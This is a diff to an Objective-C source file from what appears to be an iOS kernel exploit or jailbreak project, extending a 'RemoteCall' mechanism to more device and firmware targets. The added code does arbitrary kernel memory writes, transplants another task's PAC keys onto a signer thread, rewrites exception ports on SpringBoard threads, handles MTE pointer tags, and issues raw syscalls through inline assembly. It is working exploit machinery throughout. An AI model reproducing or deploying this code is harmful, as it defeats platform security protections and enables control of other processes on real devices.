@@ -4,6 +4,8 @@
 // LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
 
 #import "duo_milestone.h"
+#import "krw_private.h"
+#import "rc_layout.h"
 #import "../../../kexploit/terminus_backend.h"
 
 #import "offsets_24a94425.h"
@@ -96,6 +98,7 @@ uint32_t TerminusResolvedThreadROTaskOffset;
 uint32_t TerminusResolvedTaskSharedSlideOffset;
 
 static BOOL gRCDuoCleanupRequiresReboot;
+static BOOL gRCDuoCleanupReopenSuffices;
 static BOOL gRCDuoHelperQuarantined;
 static pid_t gRCDuoCleanupRebootTargetPID;
 static _Atomic pid_t gRCTargetPIDHint;
@@ -106,21 +109,26 @@ static _Thread_local BOOL gRCTargetPIDFromHint;
 static const uint32_t kRCDuoHelperTransportTimeoutMs = 45000;
 static pid_t RCTargetPIDFromArguments(void);
 static BOOL RCTargetPIDWasHinted(void);
+static int RCDuoProbePID(pid_t pid);
 
 BOOL TerminusDuoCleanupRequiresReboot(void) {
     if (!gRCDuoCleanupRequiresReboot) return NO;
     // The retained handler lives on the old SpringBoard target thread. If
     // SpringBoard has restarted, that process/thread is gone; the latch should
     // not force a device reboot when a new SpringBoard can be targeted.
-    if (gRCDuoCleanupRebootTargetPID > 0) {
-        pid_t current = RCTargetPIDFromArguments();
-        if (current > 0 && current != gRCDuoCleanupRebootTargetPID) {
-            gRCDuoCleanupRequiresReboot = NO;
-            gRCDuoCleanupRebootTargetPID = 0;
-            return NO;
-        }
+    // Ask the system, not the PID hint: that can still be the one from before a
+    // respring while the session found the real SpringBoard by name.
+    if (gRCDuoCleanupRebootTargetPID > 0 &&
+        RCDuoProbePID(gRCDuoCleanupRebootTargetPID) == ESRCH) {
+        gRCDuoCleanupRequiresReboot = NO;
+        gRCDuoCleanupRebootTargetPID = 0;
+        return NO;
     }
     return YES;
+}
+
+BOOL TerminusDuoCleanupReopenSuffices(void) {
+    return gRCDuoCleanupReopenSuffices && TerminusDuoCleanupRequiresReboot();
 }
 
 /* iPhone16,2 / 24A446 keeps the older 0xfffffff... kernel layout whose VA
@@ -136,15 +144,29 @@ static BOOL RCIsOldKernelVALayout(void) {
         target == KRWDuoRemoteCallTarget24A446H17Phone17_5 ||
         target == KRWDuoRemoteCallTarget24A446H17Phone17_1 ||
         target == KRWDuoRemoteCallTarget24A446H18Phone14 ||
+        target == KRWDuoRemoteCallTarget24A446H13Phone13_3 ||
         target == KRWDuoRemoteCallTarget24A446Phone15 ||
         target == KRWDuoRemoteCallTarget24A446Phone14Pro ||
+        target == KRWDuoRemoteCallTarget24B156A17 ||
+        target == KRWDuoRemoteCallTarget24B5089gA18Pro ||
         target == KRWDuoRemoteCallTarget24B156A13;
 }
+// Upstream derives the VA width from the live kernel base. Prefer that
+// resolved answer; the static target check above remains a fallback for probes
+// that run before the dynamic layout has been resolved.
+static uint32_t RCResolvedVABits(void) {
+    const RCDemoLayout *layout = RCDemoCurrentLayout();
+    if (layout && (layout->kernel_va_bits == 39 ||
+                   layout->kernel_va_bits == 42)) {
+        return layout->kernel_va_bits;
+    }
+    return RCIsOldKernelVALayout() ? 39 : 42;
+}
 static uint64_t RCVAMask(void) {
-    return RCIsOldKernelVALayout() ? 0x7fffffffffULL : kDuoVAMask;
+    return RCResolvedVABits() == 39 ? 0x7fffffffffULL : kDuoVAMask;
 }
 static uint64_t RCVASign(void) {
-    return RCIsOldKernelVALayout() ? 0x4000000000ULL : kDuoVASign;
+    return RCResolvedVABits() == 39 ? 0x4000000000ULL : kDuoVASign;
 }
 
 enum {
@@ -382,8 +404,6 @@ typedef struct {
     RCDuoJOPHashInputs redirectedHashInputs;
     uint64_t originalJOPHash;
     uint64_t redirectedJOPHash;
-    pthread_mutex_t mutex;
-    pthread_cond_t cond;
 } RCDuoCoopPACContext;
 
 typedef struct {
@@ -501,6 +521,15 @@ static BOOL RCDuoIssueMutexWake(RCDuoMutexWakeContext *context,
 
 BOOL krw_duo_remotecall_milestone_is_supported(void) {
     return KRWDuoRemoteCallOffsetsForCurrentTarget() != NULL;
+}
+
+BOOL krw_duo_general_pump_supported(void) {
+    if (!krw_duo_remotecall_milestone_is_supported()) return NO;
+    if (KRWDuoRemoteCallCurrentTarget() ==
+        KRWDuoRemoteCallTarget24A446H18Phone14) return NO;
+    return dlsym(RTLD_DEFAULT, "CFRunLoopRunInMode") != NULL &&
+           dlsym(RTLD_DEFAULT, "ldexp") != NULL &&
+           dlsym(RTLD_DEFAULT, "kCFRunLoopDefaultMode") != NULL;
 }
 
 static void RCLog(krw_log_block_t logger, NSString *format, ...) {
@@ -624,9 +653,14 @@ static BOOL RCWrite64(uint64_t address, uint64_t value,
             workerError.localizedDescription ?: @"unknown"]);
         return NO;
     }
-    int status = krw_kwrite64_observed(address, value);
-    if (status == KRWStatusNotReady)
+    int status;
+    if (krw_uses_socket_carrier()) {
         status = krw_kwrite64_exact(address, value);
+    } else {
+        status = krw_kwrite64_observed(address, value);
+        if (status == KRWStatusNotReady)
+            status = krw_kwrite64_exact(address, value);
+    }
     if (status == KRWStatusOK) return YES;
     if (error) {
         *error = RCError(status, [NSString stringWithFormat:
@@ -647,7 +681,9 @@ static BOOL RCWriteMonotonicMax64(uint64_t address, uint64_t value,
             workerError.localizedDescription ?: @"unknown"]);
         return NO;
     }
-    int status = krw_kmax64(address, value);
+    int status = krw_uses_socket_carrier() ?
+        krw_kwrite64_exact(address, value) :
+        krw_kmax64(address, value);
     if (status == KRWStatusOK) return YES;
     if (error) {
         *error = RCError(status, [NSString stringWithFormat:
@@ -700,21 +736,15 @@ static BOOL RCIsKernelPointer(uint64_t value) {
         (value & RCVASign()) != 0;
 }
 
-/* iPhone18,x / iPhone19,x and iPad17,x+ tag kernel heap memory (MTE). */
+/* iPhone18,x / iPhone19,x and iPad17,x+ tag kernel heap memory (MTE).
+ * The iPad Air 5 M1 is 42-bit but not MTE; its proven RemoteCall path keeps
+ * the non-MTE pointer policy and must not restore the four-bit heap tag. */
 static BOOL RCKernelUsesMTE(void) {
-    static dispatch_once_t once;
-    static BOOL usesMTE;
-    dispatch_once(&once, ^{
-        char machine[64] = {0};
-        size_t size = sizeof(machine);
-        if (sysctlbyname("hw.machine", machine, &size, NULL, 0) != 0) return;
-        if (strncmp(machine, "iPhone", 6) == 0) {
-            usesMTE = atoi(machine + 6) >= 18;
-        } else if (strncmp(machine, "iPad", 4) == 0) {
-            usesMTE = atoi(machine + 4) >= 17;
-        }
-    });
-    return usesMTE;
+    if (KRWDuoRemoteCallCurrentTarget() ==
+            KRWDuoRemoteCallTarget24A446M1) {
+        return NO;
+    }
+    return RCResolvedVABits() == 42;
 }
 
 /* On MTE kernels a heap pointer keeps its logical tag in bits 59:56. Raw
@@ -782,6 +812,53 @@ static BOOL RCReadPointer(uint64_t address, uint64_t *value,
 }
 
 /*
+ * thread_ro points at an allocated array of exception_action objects. XNU
+ * keeps that array for the thread's lifetime, even after a null-port update.
+ * Each selected mask bit chooses one entry. The exact kernel resolver supplies
+ * the entry size in bytes, and the first 8-byte field is the signed port
+ * pointer. A cleared entry has a raw zero port. Preserve a 42-bit allocation
+ * tag on the array address when the socket worker reads those fields.
+ */
+static BOOL RCExceptionActionPortsAreClear(
+    uint64_t rawActions, exception_mask_t masks, uint32_t actionSize,
+    BOOL *portsClear, NSError **error, NSString *label) {
+    if (!portsClear) {
+        if (error) *error = RCError(170,
+            @"missing exception-action state output");
+        return NO;
+    }
+    *portsClear = NO;
+    if (rawActions == 0) {
+        *portsClear = YES;
+        return YES;
+    }
+    uint64_t actions = RCPointerForAccess(rawActions);
+    if (!RCIsKernelPointer(actions) || actionSize < sizeof(uint64_t) ||
+        actionSize > 0x80 || (actionSize & 7u)) {
+        if (error) *error = RCError(170, [NSString stringWithFormat:
+            @"%@ has an invalid action array or entry size", label]);
+        return NO;
+    }
+    for (unsigned type = 1; type < 32; ++type) {
+        if (!(masks & (UINT32_C(1) << type))) continue;
+        uint64_t port = 0;
+        uint64_t offset = (uint64_t)type * actionSize;
+        uint64_t address = 0;
+        if (__builtin_add_overflow(actions, offset, &address) ||
+            !RCRead64(address, &port, error,
+                      [NSString stringWithFormat:
+                          @"%@ action[%u] port", label, type])) {
+            if (error && !*error) *error = RCError(170,
+                @"exception-action address overflow");
+            return NO;
+        }
+        if (port != 0) return YES;
+    }
+    *portsClear = YES;
+    return YES;
+}
+
+/*
  * A13 / 24B156 TRO slot.  The working A13 legacy RemoteCall walks the blocked
  * syscall thread's saved frame chain for the lck_mtx_lock return address and
  * patches the spilled X27 at fp-0x48.  The 24B156 legacy source also records
@@ -840,13 +917,14 @@ static krw_log_block_t gRCProcFindLogger;
  * proc + proc_task form the rest of the RemoteCall code uses.
  */
 static void RCDeriveProcTaskOffset(uint64_t proc) {
-    /* iPhone14,2 (Terminus PR #22), iPhone15,4 (PR #51) and the iPhone 14 Pro
-     * models also ship proc_task = 0. */
+    /* iPhone14,2 (Terminus PR #22), iPhone15,4 (PR #51), the iPhone 14 Pro
+     * models and the A14/H13 row also ship proc_task = 0. */
     KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
     if ((target != KRWDuoRemoteCallTarget24A446H18Phone16 &&
          target != KRWDuoRemoteCallTarget24A446H18Phone14 &&
          target != KRWDuoRemoteCallTarget24A446Phone15 &&
-         target != KRWDuoRemoteCallTarget24A446Phone14Pro) ||
+         target != KRWDuoRemoteCallTarget24A446Phone14Pro &&
+         target != KRWDuoRemoteCallTarget24A446H13Phone13_3) ||
         TerminusResolvedProcTaskOffset != 0 || !RCIsKernelPointer(proc)) {
         return;
     }
@@ -1521,8 +1599,9 @@ static BOOL RCDyldSlideForAddress(const void *address, intptr_t *slideOut) {
 static void RCDiscoverA13TaskSharedSlideOffset(uint64_t selfTask,
                                                uint64_t targetTask,
                                                krw_log_block_t logger) {
-    if (KRWDuoRemoteCallCurrentTarget() !=
-            KRWDuoRemoteCallTarget24B156A13 ||
+    KRWDuoRemoteCallTarget slideScanTarget = KRWDuoRemoteCallCurrentTarget();
+    if ((slideScanTarget != KRWDuoRemoteCallTarget24B156A13 &&
+         slideScanTarget != KRWDuoRemoteCallTarget24B156A17) ||
         TerminusResolvedTaskSharedSlideOffset != 0 ||
         !RCIsKernelPointer(selfTask) || !RCIsKernelPointer(targetTask)) {
         return;
@@ -1582,18 +1661,27 @@ static NSString *RCProcessIdentityName(const RCDuoProcBSDInfo *identity) {
     return [NSString stringWithUTF8String:name] ?: @"";
 }
 
-static BOOL RCProcessIdentityIsLiveSpringBoard(
+static BOOL RCProcessIdentityIsLiveNamed(
     const RCDuoProcBSDInfo *identity,
-    const RCDuoProcBSDInfo *expected) {
+    const RCDuoProcBSDInfo *expected,
+    const char *expectedName) {
+    NSString *wanted = (expectedName && expectedName[0])
+        ? [NSString stringWithUTF8String:expectedName] : @"SpringBoard";
     if (!identity || identity->status == SZOMB ||
         (identity->flags & RCProcFlagInExit) != 0 ||
-        ![RCProcessIdentityName(identity) isEqualToString:@"SpringBoard"]) {
+        ![RCProcessIdentityName(identity) isEqualToString:wanted]) {
         return NO;
     }
     return !expected ||
         (identity->pid == expected->pid &&
          identity->startSeconds == expected->startSeconds &&
          identity->startMicroseconds == expected->startMicroseconds);
+}
+
+static BOOL RCProcessIdentityIsLiveSpringBoard(
+    const RCDuoProcBSDInfo *identity,
+    const RCDuoProcBSDInfo *expected) {
+    return RCProcessIdentityIsLiveNamed(identity, expected, "SpringBoard");
 }
 
 static BOOL RCVerifyLiveSpringBoardIdentity(
@@ -1630,19 +1718,22 @@ static BOOL RCVerifyLiveSpringBoardIdentity(
  *
  * iOS kills SpringBoard when its main thread misses the watchdog check-in for
  * 60 seconds. The general session therefore lets the main run loop run for a
- * few seconds once the thread has been held for RCDuoHoldBudgetSeconds, and
- * gives the thread back for good at RCDuoHoldLimitSeconds if that did not
- * work.
+ * few seconds once the thread has been held for RCDuoHoldBudgetSeconds, checks
+ * that the main queue ran something in that time, and gives the thread back for
+ * good at RCDuoHoldLimitSeconds if it did not. On 2026-12-27 22:58 two breaks
+ * passed without a check-in and SpringBoard was killed.
  */
 enum {
-    RCDuoHoldBudgetSeconds = 20,
-    RCDuoHoldReleaseSeconds = 4,
+    RCDuoHoldBudgetSeconds = 12,
+    RCDuoHoldReleaseSeconds = 3,
+    RCDuoHoldReleaseTries = 3,
     RCDuoHoldLimitSeconds = 45,
     /* Longer than the watchdog: by then a stuck SpringBoard is being killed. */
     RCDuoReturnWaitLimitSeconds = 75,
     RCDuoReturnWaitSliceMs = 250,
 };
 static pid_t gRCDuoHeldPID;
+static char gRCDuoHeldProcessName[32] = "SpringBoard";
 static RCDuoProcBSDInfo gRCDuoHeldIdentity;
 static BOOL gRCDuoHeldIdentityKnown;
 static int gRCDuoHeldKillBaseline;
@@ -1661,22 +1752,26 @@ static int RCDuoProbePID(pid_t pid) {
     return kill(pid, 0) == 0 ? 0 : errno;
 }
 
-static void RCDuoTargetTrackBegin(pid_t pid) {
+static void RCDuoTargetTrackBegin(pid_t pid, const char *processName) {
     int queryError = 0;
     atomic_store(&gRCDuoTargetLoss, KRWDuoSessionLossNone);
     gRCDuoHeldSinceNs = 0;
     gRCDuoHoldLimitActive = NO;
     gRCDuoHeldPID = pid;
+    strlcpy(gRCDuoHeldProcessName,
+            (processName && processName[0]) ? processName : "SpringBoard",
+            sizeof(gRCDuoHeldProcessName));
     gRCDuoHeldIdentityKnown =
         RCReadProcessIdentity(pid, &gRCDuoHeldIdentity, &queryError) &&
-        RCProcessIdentityIsLiveSpringBoard(&gRCDuoHeldIdentity, NULL);
+        RCProcessIdentityIsLiveNamed(&gRCDuoHeldIdentity, NULL,
+                                     gRCDuoHeldProcessName);
     gRCDuoHeldKillBaseline = RCDuoProbePID(pid);
 }
 
 /*
- * YES once the SpringBoard that owns the held thread has exited. Its thread
- * and task are freed then, so nothing may be written to them any more. The
- * answer is latched: a later process can reuse the PID.
+ * YES once the process that owns the held thread has exited. Its thread and
+ * task are freed then, so nothing may be written to them any more. The answer
+ * is latched: a later process can reuse the PID.
  */
 static BOOL RCDuoTargetGone(void) {
     if (atomic_load(&gRCDuoTargetLoss) == KRWDuoSessionLossRestarted)
@@ -1686,8 +1781,9 @@ static BOOL RCDuoTargetGone(void) {
     RCDuoProcBSDInfo current = {0};
     if (gRCDuoHeldIdentityKnown &&
         RCReadProcessIdentity(gRCDuoHeldPID, &current, NULL)) {
-        gone = !RCProcessIdentityIsLiveSpringBoard(&current,
-                                                   &gRCDuoHeldIdentity);
+        gone = !RCProcessIdentityIsLiveNamed(&current,
+                                             &gRCDuoHeldIdentity,
+                                             gRCDuoHeldProcessName);
     } else {
         /* kill() reports success for any zombie, even one this process may
          * not signal, so a live EPERM turning into 0 is an exit as well. */
@@ -1702,11 +1798,11 @@ static BOOL RCDuoTargetGone(void) {
 static BOOL RCDuoTargetCheck(krw_log_block_t logger, NSError **error,
                              NSString *label) {
     if (!RCDuoTargetGone()) return YES;
-    RCLog(logger, @"RC DUO TARGET_GONE phase=%@ pid=%d held_s=%.1f",
-          label, (int)gRCDuoHeldPID, RCDuoHeldSeconds());
+    RCLog(logger, @"RC DUO TARGET_GONE phase=%@ target=%s pid=%d held_s=%.1f",
+          label, gRCDuoHeldProcessName, (int)gRCDuoHeldPID, RCDuoHeldSeconds());
     if (error) *error = RCError(230, [NSString stringWithFormat:
-        @"%@: SpringBoard (pid %d) is no longer running", label,
-        (int)gRCDuoHeldPID]);
+        @"%@: %s (pid %d) is no longer running", label,
+        gRCDuoHeldProcessName, (int)gRCDuoHeldPID]);
     return NO;
 }
 
@@ -6545,10 +6641,6 @@ BOOL krw_duo_port_probe(krw_log_block_t logger, NSError **error) {
         return NO;
     }
     KRWInfo info = krw_info();
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead)) {
-        if (error) *error = RCError(3, @"mapped kernel read unavailable");
-        return NO;
-    }
     pid_t pid = RCTargetPIDFromArguments();
     if (pid < 0) {
         if (error) *error = RCError(27,
@@ -6850,10 +6942,6 @@ BOOL krw_duo_ipc_pac_compare(krw_log_block_t logger, NSError **error) {
         return NO;
     }
     KRWInfo info = krw_info();
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead)) {
-        if (error) *error = RCError(3, @"mapped kernel read unavailable");
-        return NO;
-    }
     uint64_t proc = 0;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &proc, error))
         return NO;
@@ -7672,6 +7760,109 @@ cleanup:
         }
     }
     return success;
+}
+
+// Normal successful session end: run the same kernel exception-port API with
+// a null port, then prove XNU retired the live action. The captured targetTro
+// may have been replaced by thread_set_exception_ports, so every object used
+// here is re-read from the live thread and validated first.
+static BOOL RCClearTargetExceptionAction(
+    uint64_t selfTask, uint64_t targetProc, uint64_t targetTask,
+    uint64_t targetThread, uint32_t targetCtid,
+    mach_port_t dummyThreadMach, uint64_t dummyThread,
+    exception_mask_t masks, krw_log_block_t logger, NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (!MACH_PORT_VALID(dummyThreadMach) || !dummyThread) {
+        if (error) *error = RCError(170,
+            @"handler clear requires the live dummy thread port");
+        return NO;
+    }
+    uint64_t liveTargetTro = 0, liveDummyTro = 0;
+    uint64_t liveOwner = 0, liveProc = 0, liveTask = 0;
+    uint64_t liveActions = 0;
+    if (!RCReadPointer(targetThread + o->thread_t_tro, &liveTargetTro,
+                       error, @"live target thread_ro for handler clear") ||
+        !RCReadPointer(dummyThread + o->thread_t_tro, &liveDummyTro,
+                       error, @"live dummy thread_ro for handler clear") ||
+        !RCReadPointer(liveTargetTro + o->thread_ro_owner, &liveOwner,
+                       error, @"live thread_ro owner") ||
+        !RCReadPointer(liveTargetTro + o->thread_ro_proc, &liveProc,
+                       error, @"live thread_ro proc") ||
+        !RCReadPointer(liveTargetTro + o->thread_ro_task, &liveTask,
+                       error, @"live thread_ro task") ||
+        !RCRead64(liveTargetTro + o->thread_ro_exc_actions, &liveActions,
+                  error, @"live thread_ro exception actions") ||
+        liveOwner != targetThread || liveProc != targetProc ||
+        liveTask != targetTask) {
+        if (error && !*error) *error = RCError(170,
+            @"live target thread_ro did not match before handler clear");
+        return NO;
+    }
+    if (liveActions != 0) {
+        BOOL clearMayHaveChanged = NO;
+        BOOL clearDummyMutexSafe = YES;
+        RCLog(logger,
+            @"RC DUO HANDLER clear begin tro=0x%016llx actions=0x%016llx",
+            liveTargetTro, liveActions);
+        if (!RCSetExceptionPortWithTRODance(
+                selfTask, targetTask, targetThread, liveTargetTro,
+                targetCtid, dummyThreadMach, dummyThread, liveDummyTro,
+                masks, MACH_PORT_NULL,
+                EXCEPTION_STATE | MACH_EXCEPTION_CODES,
+                ARM_THREAD_STATE64, NULL,
+                &clearMayHaveChanged, &clearDummyMutexSafe, NULL,
+                logger, error)) {
+            if (!clearDummyMutexSafe && error && !*error) {
+                *error = RCError(170,
+                    @"handler-clear dummy mutex was not released");
+            }
+            return NO;
+        }
+        if (!clearDummyMutexSafe) {
+            if (error && !*error) *error = RCError(170,
+                @"handler-clear dummy mutex was not released");
+            return NO;
+        }
+        if (!RCQuiesceTransport(kRCDuoHelperTransportTimeoutMs,
+                                logger, error, @"post-handler-clear")) {
+            return NO;
+        }
+        RCLog(logger,
+            @"RC DUO HANDLER null_port=1 changed=%d tro=0x%016llx",
+            clearMayHaveChanged, liveTargetTro);
+    }
+    uint64_t clearedTro = 0, clearedOwner = 0;
+    uint64_t clearedProc = 0, clearedTask = 0, clearedActions = 0;
+    if (!RCReadPointer(targetThread + o->thread_t_tro, &clearedTro,
+                       error, @"cleared target thread_ro") ||
+        !RCReadPointer(clearedTro + o->thread_ro_owner, &clearedOwner,
+                       error, @"cleared thread_ro owner") ||
+        !RCReadPointer(clearedTro + o->thread_ro_proc, &clearedProc,
+                       error, @"cleared thread_ro proc") ||
+        !RCReadPointer(clearedTro + o->thread_ro_task, &clearedTask,
+                       error, @"cleared thread_ro task") ||
+        !RCRead64(clearedTro + o->thread_ro_exc_actions, &clearedActions,
+                  error, @"cleared thread_ro exception actions") ||
+        clearedOwner != targetThread || clearedProc != targetProc ||
+        clearedTask != targetTask) {
+        if (error && !*error) *error = RCError(170,
+            @"target thread_ro did not match after handler clear");
+        return NO;
+    }
+    BOOL clearedActionPorts = NO;
+    if (!RCExceptionActionPortsAreClear(
+            clearedActions, masks, o->exception_action_size,
+            &clearedActionPorts, error,
+            @"cleared target exception actions") ||
+        !clearedActionPorts) {
+        if (error && !*error) *error = RCError(170,
+            @"target exception-action ports did not clear through XNU");
+        return NO;
+    }
+    RCLog(logger,
+        @"RC DUO HANDLER cleared=1 tro=0x%016llx actions=0x%016llx selected_ports=0",
+        clearedTro, clearedActions);
+    return YES;
 }
 
 BOOL krw_duo_owned_helper_probe(RCDuoWorkerIO *io,
@@ -8801,45 +8992,102 @@ static BOOL RCExecuteCooperativePACSignerWithJOPHashes(
     uint64_t *originalJOPHash, uint64_t *redirectedJOPHash,
     NSError **error);
 
+// BEGIN cooperative signer stop
+/* Phases of the cooperative signer thread. It spins between requests, so one
+ * that is not stopped uses a whole core until iOS kills the app for it
+ * (Cyanide.cpu_resource_fatal reports of 2026-12-26 to 28). */
+enum {
+    RCDuoCoopReady = 1,
+    RCDuoCoopRun = 2,
+    RCDuoCoopDone = 3,
+    RCDuoCoopStop = 4,
+    RCDuoCoopStopped = 5,
+    RCDuoCoopPark = 6,
+    RCDuoCoopParked = 7,
+};
+
+/*
+ * Called by the signer thread while it waits. The thread runs with another
+ * task's PAC keys: it can't return into frames signed with its own, nor call
+ * through authenticated pointers. So both ends are bare system calls.
+ * bsdthread_terminate is how a pthread ends itself; its stack stays allocated,
+ * as it did with thread_terminate.
+ */
+__attribute__((always_inline))
+static inline void RCDuoCoopCheckStop(RCDuoCoopPACContext *context) {
+    const int phase = atomic_load_explicit(&context->phase,
+                                           memory_order_acquire);
+    if (phase == RCDuoCoopStop) {
+        /* The owner may free context as soon as it sees this. */
+        atomic_store_explicit(&context->phase, RCDuoCoopStopped,
+                              memory_order_release);
+        for (;;) {
+            register uint64_t x0 __asm__("x0") = 0;
+            register uint64_t x1 __asm__("x1") = 0;
+            register uint64_t x2 __asm__("x2") = 0;
+            register uint64_t x3 __asm__("x3") = 0;
+            register uint64_t x16 __asm__("x16") = 361; /* bsdthread_terminate */
+            __asm__ volatile("svc #0x80"
+                : "+r"(x0), "+r"(x1), "+r"(x2), "+r"(x3), "+r"(x16)
+                : : "x17", "cc", "memory");
+        }
+    }
+    if (phase == RCDuoCoopPark) {
+        atomic_store_explicit(&context->phase, RCDuoCoopParked,
+                              memory_order_release);
+        for (;;) {
+            register uint64_t x0 __asm__("x0") = 0;
+            register uint64_t x1 __asm__("x1") = 2;     /* SWITCH_OPTION_WAIT */
+            register uint64_t x2 __asm__("x2") = 10000; /* ms */
+            register int64_t x16 __asm__("x16") = -61;  /* thread_switch */
+            __asm__ volatile("svc #0x80"
+                : "+r"(x0), "+r"(x1), "+r"(x2), "+r"(x16)
+                : : "x17", "cc", "memory");
+        }
+    }
+}
+
+/* Asks the signer thread to stop or to sleep; NO if it didn't answer in time. */
+static BOOL RCDuoCoopRequest(RCDuoCoopPACContext *context, int request,
+                             int answer) {
+    if (!context) return NO;
+    for (unsigned tick = 0; tick < 500; ++tick) {
+        int phase = atomic_load_explicit(&context->phase,
+                                         memory_order_acquire);
+        if (phase == answer) return YES;
+        /* A request being signed ends in Done first. */
+        if (phase == RCDuoCoopReady || phase == RCDuoCoopDone)
+            atomic_compare_exchange_strong_explicit(&context->phase, &phase,
+                request, memory_order_acq_rel, memory_order_acquire);
+        usleep(1000);
+    }
+    return NO;
+}
+// END cooperative signer stop
+
+/* For a signer whose kernel thread must stay allocated: keep it, but asleep. */
+static void RCDuoParkPACSigner(RCDuoPACSigner *signer, krw_log_block_t logger) {
+    if (!signer->cooperativeCreated) return;
+    const BOOL parked = RCDuoCoopRequest(signer->cooperative, RCDuoCoopPark,
+                                         RCDuoCoopParked);
+    RCLog(logger, @"RC DUO CLEANUP pac_signer_parked=%d", parked);
+}
+
 static void RCInitializePACSigner(RCDuoPACSigner *signer) {
     memset(signer, 0, sizeof(*signer));
     signer->thread = MACH_PORT_NULL;
     signer->exceptionPort = MACH_PORT_NULL;
 }
 
-static void RCDuoCoopPACSetPhase(RCDuoCoopPACContext *context, int phase) {
-    pthread_mutex_lock(&context->mutex);
-    atomic_store_explicit(&context->phase, phase, memory_order_release);
-    pthread_cond_broadcast(&context->cond);
-    pthread_mutex_unlock(&context->mutex);
-}
-
-static BOOL RCDuoCoopPACWaitForPhase(RCDuoCoopPACContext *context,
-                                     int phase, long timeoutMs) {
-    struct timespec limit = {
-        .tv_sec = (time_t)(timeoutMs / 1000),
-        .tv_nsec = (long)((timeoutMs % 1000) * 1000000L),
-    };
-    pthread_mutex_lock(&context->mutex);
-    while (atomic_load_explicit(&context->phase, memory_order_acquire) != phase) {
-        if (pthread_cond_timedwait_relative_np(
-                &context->cond, &context->mutex, &limit) == ETIMEDOUT) break;
-    }
-    BOOL reached = atomic_load_explicit(&context->phase,
-                                        memory_order_acquire) == phase;
-    pthread_mutex_unlock(&context->mutex);
-    return reached;
-}
-
 static void RCDestroyPACSigner(RCDuoPACSigner *signer) {
-    RCDuoCoopPACContext *cooperative = signer->cooperative;
     if (MACH_PORT_VALID(signer->thread)) {
-        // The cooperative helper must never return from its thread routine:
-        // its PAC keys are transplanted to the target's, so the return address
-        // its prologue signed with this thread's original B key would fail
-        // retab (EXC_ARM_PAC_FAIL). Kill it from the kernel as before; it now
-        // sleeps on the condition variable instead of spinning.
-        kern_return_t kr = thread_terminate(signer->thread);
+        const BOOL stopped = signer->cooperativeCreated &&
+            RCDuoCoopRequest(signer->cooperative, RCDuoCoopStop,
+                             RCDuoCoopStopped);
+        kern_return_t kr = stopped ? KERN_SUCCESS :
+            thread_terminate(signer->thread);
+        if (signer->cooperativeCreated && !stopped)
+            printf("RC DUO PAC cleanup stopped=0 thread_terminate=0x%x\n", kr);
         if (kr != KERN_SUCCESS) {
             fprintf(stderr,
                 "RC DUO PAC cleanup quarantined=1 thread_terminate=0x%x\n",
@@ -8854,11 +9102,7 @@ static void RCDestroyPACSigner(RCDuoPACSigner *signer) {
     }
     RCDestroyPort(signer->exceptionPort);
     free(signer->stack);
-    if (cooperative) {
-        pthread_cond_destroy(&cooperative->cond);
-        pthread_mutex_destroy(&cooperative->mutex);
-        free(cooperative);
-    }
+    free(signer->cooperative);
     RCInitializePACSigner(signer);
 }
 
@@ -9166,12 +9410,13 @@ static void *RCDuoCooperativePACThread(void *rawContext) {
     RCDuoCoopPACContext *context = rawContext;
     atomic_store_explicit(&context->threadPort, mach_thread_self(),
                           memory_order_relaxed);
-    RCDuoCoopPACSetPhase(context, 1);
+    atomic_store_explicit(&context->phase, 1, memory_order_release);
     for (;;) {
-        pthread_mutex_lock(&context->mutex);
-        while (atomic_load_explicit(&context->phase, memory_order_acquire) != 2)
-            pthread_cond_wait(&context->cond, &context->mutex);
-        pthread_mutex_unlock(&context->mutex);
+        while (atomic_load_explicit(&context->phase,
+                                    memory_order_acquire) != 2) {
+            RCDuoCoopCheckStop(context);
+            __asm__ volatile("yield");
+        }
         uint64_t first = atomic_load_explicit(&context->first,
                                                memory_order_relaxed);
         uint64_t firstModifier = atomic_load_explicit(
@@ -9203,12 +9448,10 @@ static void *RCDuoCooperativePACThread(void *rawContext) {
             context->redirectedJOPHash = RCComputeThreadStateJOPHash(
                 &context->redirectedHashInputs);
         }
-        pthread_mutex_lock(&context->mutex);
         atomic_store_explicit(&context->phase, 3, memory_order_release);
-        pthread_cond_broadcast(&context->cond);
-        while (atomic_load_explicit(&context->phase, memory_order_acquire) == 3)
-            pthread_cond_wait(&context->cond, &context->mutex);
-        pthread_mutex_unlock(&context->mutex);
+        while (atomic_load_explicit(&context->phase,
+                                    memory_order_acquire) == 3)
+            __asm__ volatile("yield");
     }
 }
 
@@ -9221,43 +9464,29 @@ static BOOL RCPrepareCooperativePACSigner(uint64_t selfTask,
         if (error) *error = RCError(56, @"target PAC keys were both zero");
         return NO;
     }
-    RCDuoCoopPACContext *context = calloc(1, sizeof(*context));
-    if (!context) {
+    signer->cooperative = calloc(1, sizeof(*signer->cooperative));
+    if (!signer->cooperative) {
         if (error) *error = RCError(87,
             @"cooperative signer context allocation failed");
         return NO;
     }
-    if (pthread_mutex_init(&context->mutex, NULL) != 0) {
-        free(context);
-        if (error) *error = RCError(87,
-            @"cooperative signer mutex init failed");
-        return NO;
-    }
-    if (pthread_cond_init(&context->cond, NULL) != 0) {
-        pthread_mutex_destroy(&context->mutex);
-        free(context);
-        if (error) *error = RCError(87,
-            @"cooperative signer condition init failed");
-        return NO;
-    }
-    signer->cooperative = context;
     pthread_t pthread;
     int createResult = pthread_create(&pthread, NULL,
-        RCDuoCooperativePACThread, context);
+        RCDuoCooperativePACThread, signer->cooperative);
     if (createResult != 0) {
-        signer->cooperative = NULL;
-        pthread_cond_destroy(&context->cond);
-        pthread_mutex_destroy(&context->mutex);
-        free(context);
         if (error) *error = RCError(87,
             @"cooperative signer pthread_create failed");
         return NO;
     }
     pthread_detach(pthread);
     signer->cooperativeCreated = YES;
-    (void)RCDuoCoopPACWaitForPhase(context, 1, 2000);
+    for (unsigned tick = 0; tick < 200; ++tick) {
+        if (atomic_load_explicit(&signer->cooperative->phase,
+                                 memory_order_acquire) == 1) break;
+        usleep(10000);
+    }
     signer->thread = atomic_load_explicit(
-        &context->threadPort, memory_order_acquire);
+        &signer->cooperative->threadPort, memory_order_acquire);
     if (!MACH_PORT_VALID(signer->thread)) {
         if (error) *error = RCError(87,
